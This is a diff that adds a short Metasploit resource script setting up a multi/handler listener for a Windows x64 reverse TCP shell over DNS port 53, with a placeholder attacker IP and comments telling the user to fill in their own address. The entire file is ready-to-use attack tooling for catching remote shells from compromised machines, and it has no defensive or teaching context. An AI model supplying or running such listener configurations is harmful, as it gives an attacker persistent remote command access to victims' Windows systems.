@@ -1,0 +1,11 @@
+# Windows x64 Command Shell Reverse TCP DNS
+use exploit/multi/handler
+set payload windows/x64/shell/reverse_tcp_dns
+set LHOST YOUR_IP
+set LPORT 53
+set ExitOnSession false
+# run -j
+
+# INSTRUCTIONS (commented):
+# Replace YOUR_IP and LPORT
+# Useful for lightweight DNS-based reverse shell
